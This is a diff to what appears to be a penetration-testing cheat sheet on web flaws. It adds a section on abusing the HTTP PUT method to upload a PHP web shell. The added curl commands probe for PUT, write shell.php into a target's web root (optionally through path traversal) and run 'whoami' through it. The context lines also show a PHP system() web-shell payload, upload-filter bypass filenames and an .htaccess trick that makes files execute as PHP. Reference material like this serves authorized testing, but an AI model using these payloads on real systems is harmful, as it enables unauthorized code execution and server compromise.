@@ -8,7 +8,7 @@ category: LFI, upload, command injection, SSTI
 platforms: [web, linux]
 services: [http, https]
 ports: [80, 443, 8080, 8443]
-tags: [web, lfi, rfi, file-upload, command-injection, ssti, xss]
+tags: [web, lfi, rfi, file-upload, http-put, webdav, command-injection, ssti, xss]
 attack: [T1190, T1059]
 summary: The web flaws that turn a page into code execution or file read, beyond SQL injection. Local and remote file inclusion, upload bypasses, command injection and template injection, with the payloads to confirm each.
 references:
@@ -38,6 +38,18 @@ GIF89a; <?php system($_GET['c']); ?>                          # magic bytes + co
 shell.php%00.png / shell.php.png / shell.pHp                  # null byte / double ext / case
 .htaccess -> AddType application/x-httpd-php .xyz             # make .xyz run as PHP
 ```
+
+## HTTP PUT upload (dangerous methods)
+
+When the server allows the `PUT` method — a WebDAV mount, a misconfigured vhost, or a file server with an HTTP listener (Core FTP, HFS…) — you write a web shell straight into the web root with no upload form at all, then browse to it:
+
+```bash
+curl -ks -X OPTIONS https://TARGET/ -i | grep -i '^Allow'               # does it list PUT?
+curl -k -X PUT --basic -u user:pass --data-binary @shell.php --path-as-is https://TARGET/shell.php
+curl -k "https://TARGET/shell.php?c=whoami"                             # execute it
+```
+
+`--data-binary @file` sends the file byte-for-byte; `--path-as-is` stops curl collapsing `../` and `./`, so the same request also writes through a path-traversal into another directory. Add `-H "Host: TARGET"` if the listener is picky about the vhost.
 
 ## Command injection
 
